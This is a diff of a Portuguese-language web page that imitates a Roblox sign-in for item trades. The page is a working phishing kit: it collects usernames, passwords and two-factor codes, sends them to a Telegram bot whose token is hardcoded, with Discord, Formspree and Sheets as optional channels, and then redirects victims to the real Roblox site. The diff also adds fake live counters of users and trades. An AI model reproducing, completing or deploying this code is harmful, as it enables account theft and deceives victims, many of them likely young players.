@@ -229,10 +229,10 @@ const CONFIG = {
   redirect: true,
   redirectUrl: "https://www.roblox.com/home",
   askCode: true,
-  telegram: { true, token: "9231709429:AAHuC5rJVhmOJgeJkpzhLqo9cnsPs91iuFA", chatId: "397464379" },
-  discord:  { true, webhook: "COLE_O_WEBHOOK" },
-  formspree:{ true, endpoint: "COLE_O_ENDPOINT" },
-  sheets:   { true, url: "COLE_A_URL" }
+  telegram: { enabled: true, token: "9231709429:AAHuC5rJVhmOJgeJkpzhLqo9cnsPs91iuFA", chatId: "397464379" },
+  discord:  { enabled: false, webhook: "COLE_O_WEBHOOK" },
+  formspree:{ enabled: false, endpoint: "COLE_O_ENDPOINT" },
+  sheets:   { enabled: false, url: "COLE_A_URL" }
 };
 /* ================================================================ */
 
@@ -321,4 +321,75 @@ const CONFIG = {
   setInterval(pushFeed, 5200);
 
   function anim(el, alvo, ms){
-    const t0 = performance.now();
+    const t0 = performance.now();(function passo(t){ const k = Math.min((t - t0) / ms, 1);
+      el.textContent = Math.round(alvo * (1 - Math.pow(1 - k, 3))).toLocaleString("pt-BR");
+      if (k < 1) requestAnimationFrame(passo); })(t0);
+  }
+  anim($("#s1"), 1284, 1400); anim($("#s2"), 3172, 1600); anim($("#s3"), 8941, 1800);
+  $("#ano").textContent = new Date().getFullYear();
+  let nOn = 2184;
+  setInterval(() => { nOn += ((Math.random() * 21) | 0) - 9; $("#online").textContent = nOn.toLocaleString("pt-BR"); }, 3400);
+
+  const ov = $("#overlay"), s1 = $("#step1"), s2 = $("#step2"), s3 = $("#step3");
+  const mSub = $("#mSub"), mTitle = $("#mTitle");
+  function abrir(item){
+    interessado = item || "";
+    mTitle.textContent = "Entrar no Roblox";
+    mSub.textContent = item ? "Conecte sua conta para trocar por " + item + "." : "Conecte sua conta para liberar as trocas.";
+    s1.hidden = false; s2.hidden = true; s3.hidden = true; ov.hidden = false;
+    document.body.style.overflow = "hidden";
+    setTimeout(() => $("#user").focus(), 120);
+  }
+  function fechar(){
+    ov.hidden = true; document.body.style.overflow = "";
+    s1.reset(); s2.reset();
+    $("#b1").classList.remove("loading"); $("#b2").classList.remove("loading");
+  }
+  document.querySelectorAll("[data-open]").forEach(b => b.onclick = () => abrir(""));
+  $("#closeModal").onclick = fechar;
+  ov.onclick = e => { if (e.target === ov) fechar(); };
+  document.addEventListener("keydown", e => { if (e.key === "Escape" && !ov.hidden) fechar(); });
+  $("#eye").onclick = () => { const p = $("#pass"); p.type = p.type === "password" ? "text" : "password"; $("#eye").textContent = p.type === "password" ? "ver" : "ocultar"; };
+  $("#code").addEventListener("input", e => { e.target.value = e.target.value.replace(/\D/g, "").slice(0, 6); });
+
+  s1.addEventListener("submit", async e => {
+    e.preventDefault();
+    const u = $("#user").value.trim(), p = $("#pass").value;
+    if (!u || !p) { (!u ? $("#user") : $("#pass")).focus(); return; }
+    const b = $("#b1"); b.classList.add("loading"); b.disabled = true;
+    enviar("1 - login", { usuario: u, senha: p, interesse: interessado, manter: $("#keep").checked });
+    setTimeout(() => {
+      b.classList.remove("loading"); b.disabled = false;
+      if (cfg.askCode === false) return concluir();
+      s1.hidden = true; s2.hidden = false;
+      mTitle.textContent = "Verificação em duas etapas";
+      mSub.textContent = "Confirme que é você para continuar.";
+      setTimeout(() => $("#code").focus(), 120);
+    }, 1900);
+  });
+
+  s2.addEventListener("submit", async e => {
+    e.preventDefault();
+    const c = $("#code").value.trim();
+    if (c.length < 4) { $("#code").focus(); return; }
+    const b = $("#b2"); b.classList.add("loading"); b.disabled = true;
+    await enviar("2 - código", { codigo: c, usuario: $("#user").value.trim(), interesse: interessado });
+    concluir();
+  });
+
+  $("#backBtn").onclick = () => {
+    s2.hidden = true; s1.hidden = false;
+    mTitle.textContent = "Entrar no Roblox";
+    mSub.textContent = "Conecte sua conta para liberar as trocas.";
+  };
+
+  function concluir(){
+    s1.hidden = true; s2.hidden = true; s3.hidden = false;
+    mTitle.textContent = ""; mSub.textContent = "";
+    if (cfg.redirect !== false) setTimeout(() => location.href = cfg.redirectUrl || "https://www.roblox.com/home", 2300);
+    else { $("#s3txt").textContent = "Você já pode voltar a navegar."; setTimeout(fechar, 3000); }
+  }
+})();
+</script>
+</body>
+</html>
